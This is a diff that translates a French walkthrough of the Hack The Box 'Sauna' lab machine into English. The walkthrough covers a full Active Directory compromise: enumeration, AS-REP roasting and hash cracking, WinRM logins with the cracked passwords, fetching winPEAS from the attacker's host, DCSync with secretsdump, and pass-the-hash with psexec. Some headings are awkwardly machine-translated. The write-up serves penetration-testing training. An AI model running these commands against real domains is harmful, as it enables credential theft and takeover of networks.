@@ -41,19 +41,19 @@ layout:
 
 ## Reconnaissance: <a href="#reconnaissance" id="reconnaissance"></a>
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (1585).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2107).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.175 -oG allPorts
@@ -61,13 +61,13 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.175 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1586).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :**\
-Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:**\
+Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1587).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :**\
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Port Version Scan with Nmap :**\
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,9389,49668,49675,49676,49677,49736,49802 10.10.10.175 -oN targeted
@@ -75,11 +75,11 @@ nmap -sCV -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,9389,49668,49675
 
 <figure><img src="../../../.gitbook/assets/image (1588).png" alt=""><figcaption></figcaption></figure>
 
-## **Énumération et Exploitation:**
+## **List and exploitation:**
 
-### **Reconnaissance SMB:**
+### **Recognition SMB:**
 
-Utilisation de CrackMapExec pour identifier le système d'exploitation
+Using CrackMapExec to identify the operating system
 
 ```bash
 crackmapexec smb 10.10.10.175
@@ -87,11 +87,11 @@ crackmapexec smb 10.10.10.175
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1589).png" alt=""><figcaption></figcaption></figure></div>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP.<br>
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file.<br>
 
 <figure><img src="../../../.gitbook/assets/image (1590).png" alt=""><figcaption></figcaption></figure>
 
-#### Exploration des partages SMB sur le réseau pour identifier les ressources partagées mais aucun resultat.
+#### Exploring SMB sharing on the network to identify shared resources but no results.
 
 ```bash
 crackmapexec smb 10.10.10.175 --shares
@@ -111,9 +111,9 @@ smbclient -L 10.10.10.175 -N
 
 <figure><img src="../../../.gitbook/assets/image (1593).png" alt=""><figcaption></figcaption></figure>
 
-### **Reconnaissance RPC:**
+### **Recognition RPC:**
 
-Utilisation de rpcclient pour interagir avec les services RPC et collecter des informations sur les ressources
+Use of rpcclient to interact with CPP services and collect resource information
 
 ```bash
 rpcclient -U "" 10.10.10.175 -N
@@ -122,11 +122,11 @@ enumdomusers
 
 <figure><img src="../../../.gitbook/assets/image (1594).png" alt=""><figcaption></figcaption></figure>
 
-### **Reconnaissance LDAP:**
+### **Recognition LDAP:**
 
 {% embed url="https://book.hacktricks.xyz/network-services-pentesting/pentesting-ldap#ldapsearch" %}
 
-#### Analyse des informations LDAP pour obtenir des détails sur la structure du domaine et les utilisateurs.
+#### Analysis of LDAP information for details on domain structure and users.
 
 ```bash
 ldapsearch -x -H ldap://10.10.10.175 -s base namingcontexts
@@ -134,9 +134,9 @@ ldapsearch -x -H ldap://10.10.10.175 -s base namingcontexts
 
 <figure><img src="../../../.gitbook/assets/image (1595).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des Informations LDAP**
+**Analysis of LDAP Information**
 
-Analyse des détails sur la structure du domaine et les utilisateurs.
+Analysis of details on the structure of the domain and users.
 
 ```bash
 ldapsearch -x -H ldap://10.10.10.175 -b 'DC=EGOTISTICAL-BANK,DC=LOCAL
@@ -152,11 +152,11 @@ ldapsearch -x -H ldap://10.10.10.175 -b 'DC=EGOTISTICAL-BANK,DC=LOCAL' | grep "d
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1596).png" alt=""><figcaption></figcaption></figure></div>
 
-### Énumération des Utilisateurs:
+### List of Users:
 
 <figure><img src="../../../.gitbook/assets/image (1597).png" alt=""><figcaption></figcaption></figure>
 
-#### Création d'un fichier `users.txt` contenant des noms d'utilisateurs potentiels.
+#### Create a `users.txt` file containing potential user names.
 
 ```
 hugosmith
@@ -195,9 +195,9 @@ sophie.driver
 sdriver
 ```
 
-### **Énumération des Utilisateurs via Kerberos**
+### **List of Users via Kerberos**
 
-Utilisation de `kerbrute` pour énumérer les utilisateurs valides.
+Using `kerbrute` to list valid users.
 
 ```bash
 ./kerbrute userenum -d egotistical-bank.local --dc 10.10.10.175 users.txt
@@ -205,9 +205,9 @@ Utilisation de `kerbrute` pour énumérer les utilisateurs valides.
 
 <figure><img src="../../../.gitbook/assets/image (1600).png" alt=""><figcaption></figcaption></figure>
 
-### **Énumération des Utilisateurs via Impacket**
+### **List of Users via Impacket**
 
-Utilisation de `impacket-GetNPUsers` pour énumérer les utilisateurs valides sans mot de passe.
+Using `impacket-GetNPUsers` to list valid users without passwords.
 
 ```bash
 impacket-GetNPUsers egotistical-bank.local/ -no-pass -usersfile users.txt
@@ -217,16 +217,16 @@ impacket-GetNPUsers egotistical-bank.local/ -no-pass -usersfile users.txt
 
 ### Attaque par Force Brute:
 
-Utilisation de John pour cracker le hash récupéré.
+Using John to crack the recovered hash.
 
 <pre class="language-bash"><code class="lang-bash"><strong>john --wordlist=/usr/share/wordlists/rockyou.txt hash
 </strong></code></pre>
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1602).png" alt=""><figcaption></figcaption></figure></div>
 
-#### Connexion et Contrôle à Distance
+#### Connection and Remote Control
 
-Utilisation de WinRM pour se connecter à distance.
+Using WinRM to connect remotely.
 
 ```bash
 crackmapexec smb 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
@@ -238,7 +238,7 @@ crackmapexec smb 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
 
 <figure><img src="../../../.gitbook/assets/image (1604).png" alt=""><figcaption></figcaption></figure>
 
-Dans cet exemple, la connexion est possible parce que l'utilisateur _fsmith_ est membre du groupe \*Remote Management Users
+In this example, connection is possible because the user  fsmith  is a member of the \*Remote Management Users group
 
 ```bash
 crackmapexec winrm 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
@@ -246,9 +246,9 @@ crackmapexec winrm 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1605).png" alt=""><figcaption></figcaption></figure></div>
 
-#### **Connexion avec Evil-WinRM**
+#### **Login with Evil-WinRM**
 
-Utilisation de Evil-WinRM pour une connexion interactive via WinRM.
+Using Evil-WinRM for an interactive connection via WinRM.
 
 ```bash
 evil-winrm -i 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
@@ -256,27 +256,27 @@ evil-winrm -i 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
 
 <figure><img src="../../../.gitbook/assets/image (1584).png" alt=""><figcaption></figcaption></figure>
 
-## Élévation de privilége:
+## Elevation of privilege:
 
-#### **Vérification des Privilèges Spéciaux:**
+#### **Special Privileges Check:**
 
-Utilisation de `whoami /priv` pour vérifier les privilèges spéciaux.
+Using `whoami /priv` to check special privileges.
 
 <figure><img src="../../../.gitbook/assets/image (2108).png" alt=""><figcaption></figcaption></figure>
 
-#### **Recherche de Nouveaux Utilisateurs**
+#### **Search for New Users**
 
-Utilisation de `net user` pour rechercher de nouveaux utilisateurs.
+Using `net user` to search for new users.
 
 <figure><img src="../../../.gitbook/assets/image (2109).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de Credentials pour l'Utilisateur "svc\_loanmgr"**
+**Credentials search for user "svc\ loanmgr"**
 
-### **Reconnaissance avec** winPEAS.exe
+### **Recognition with** winPEAS.exe
 
 {% embed url="https://github.com/carlospolop/PEASS-ng/releases/tag/20220717" %}
 
-Téléchargement et exécution de l'outil de reconnaissance winPEAS
+Download and run winPEAS recognition tool
 
 ```bash
 Invoke-WebRequest -Uri "http://10.10.14.4:445/winPEASx64.exe" -OutFile "winPEAS.exe"
@@ -287,13 +287,13 @@ Invoke-WebRequest -Uri "http://10.10.14.4:445/winPEASx64.exe" -OutFile "winPEAS.
 
 <figure><img src="../../../.gitbook/assets/image (2111).png" alt=""><figcaption></figcaption></figure>
 
-### Validation des identifiants trouvés avec crackmapexec :
+### Validation of IDs found with crackmapexec:
 
-Les identifiants de connexion automatique pour l'utilisateur `svc_loanmgr` ont été trouvés, avec le mot de passe
+Automatic login credentials for user `svc_loanmgr` have been found, with password
 
 <figure><img src="../../../.gitbook/assets/image (2112).png" alt=""><figcaption></figcaption></figure>
 
-#### Utilisation de crackmapexec pour valider que le mot de passe est correct.
+#### Using crackmapexec to validate that the password is correct.
 
 ```bash
 crackmapexec winrm 10.10.10.175 -u 'svc_loanmgr' -p 'Moneymakestheworldgoround!'
@@ -301,7 +301,7 @@ crackmapexec winrm 10.10.10.175 -u 'svc_loanmgr' -p 'Moneymakestheworldgoround!'
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2115).png" alt=""><figcaption></figcaption></figure></div>
 
-### Connexion avec les identifiants "svc\_loanmgr" :
+### Connection with "svc\ loanmgr" IDs:
 
 ```bash
 evil-winrm -i 10.10.10.175 -u 'svc_loanmgr' -p 'Moneymakestheworldgoround!'
@@ -309,7 +309,7 @@ evil-winrm -i 10.10.10.175 -u 'svc_loanmgr' -p 'Moneymakestheworldgoround!'
 
 <figure><img src="../../../.gitbook/assets/image (2116).png" alt=""><figcaption></figcaption></figure>
 
-## Énumération du Domaine avec Bloodhound :
+## List of the Domain with Bloodhound:
 
 <details>
 
@@ -321,7 +321,7 @@ neo4j console &> /dev/null & disown
 lsof -i:7474
 ```
 
-#### Connexion à Bloodhound avec les identifiants neo4j:neo4j.
+#### Connection to Bloodhound with neo4j:neo4j credentials.
 
 <img src="../../../.gitbook/assets/image (2117).png" alt="" data-size="original">
 
@@ -341,32 +341,32 @@ bloodhound &> /dev/null & disown
 
 <figure><img src="../../../.gitbook/assets/image (2119).png" alt=""><figcaption></figcaption></figure>
 
-### Transfert des données collectées vers Linux et importation dans Bloodhound
+### Transfer of collected data to Linux and import into Bloodhound
 
-#### Création d'un fichier .zip avec les résultats de la collecte.
+#### Create a.zip file with the results of the collection.
 
 ```bash
 Import-Module .\sharhound.ps1
 Invoke-BloodHound -CollectionMethod All
 ```
 
-#### Téléchargement du fichier zip depuis la machine Windows vers Linux.
+#### Download the zip file from Windows machine to Linux.
 
 ```powershell
 download PS C:\windows\temp\privesc\file.zip file.zip
 ```
 
-#### Importation du fichier zip dans Bloodhound.
+#### Import zip file to Bloodhound.
 
 <figure><img src="../../../.gitbook/assets/image (1578).png" alt=""><figcaption></figcaption></figure>
 
-### Analyse et Exploitation:
+### Analysis and operation:
 
 #### Filtrage pour le chemin le plus court vers l'administration
 
 <figure><img src="../../../.gitbook/assets/image (1579).png" alt=""><figcaption></figcaption></figure>
 
-#### L'outil indique la possibilité d'effectuer une attaque DCsync.
+#### The tool indicates the possibility of performing a DCsync attack.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1580).png" alt=""><figcaption></figcaption></figure></div>
 
@@ -374,7 +374,7 @@ download PS C:\windows\temp\privesc\file.zip file.zip
 
 {% embed url="https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/dcsync" %}
 
-#### Utilisation de secretsdump pour obtenir le hash NT de l'utilisateur administrateur.
+#### Using secretsdump to get the NT hash from the administrator user.
 
 ```bash
 impacket-secretsdump EGOTISTICAL-BANK.LOCAL/svc_loanmgr@10.10.10.175
@@ -382,7 +382,7 @@ impacket-secretsdump EGOTISTICAL-BANK.LOCAL/svc_loanmgr@10.10.10.175
 
 <figure><img src="../../../.gitbook/assets/image (1581).png" alt=""><figcaption></figcaption></figure>
 
-#### Utilisation de psexec pour exécuter une cmd en tant qu'administrateur en utilisant le hash NT.
+#### Using psexec to run a cmd as an administrator using the NT hash.
 
 ```bash
 impacket-psexec EGOTISTICAL-BANK.LOCAL/Administrator@10.10.10.175 cmd.exe -hashes :823452073d75b9d1cf70ebdf86c7f98e
